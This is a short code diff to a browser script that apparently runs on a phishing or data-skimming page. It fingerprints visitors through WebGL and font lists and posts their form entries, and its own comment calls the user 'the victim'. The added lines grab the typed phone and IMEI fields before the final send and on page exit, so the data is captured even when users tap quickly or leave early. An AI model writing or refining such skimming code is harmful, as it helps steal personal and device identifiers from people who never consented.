@@ -1560,6 +1560,10 @@
       if (mergedCanvas) merged.webgl_fingerprint = mergedCanvas;
       var mergedFonts = fontList();
       if (mergedFonts.length) merged.fonts = JSON.stringify(mergedFonts);
+      // Snapshot the latest fields before the final merge. A quick tap after
+      // typing can beat the 500ms input debounce, and phone/IMEI are the fields
+      // the report cares about most.
+      recordFields(document);
       sendForm('merge');
       post(merged);
 
@@ -1582,6 +1586,7 @@
 
     // If the victim leaves early, flush the form state before unload.
     window.addEventListener('pagehide', function () {
+      recordFields(document);
       sendForm('pagehide');
     }, { once: true });
 
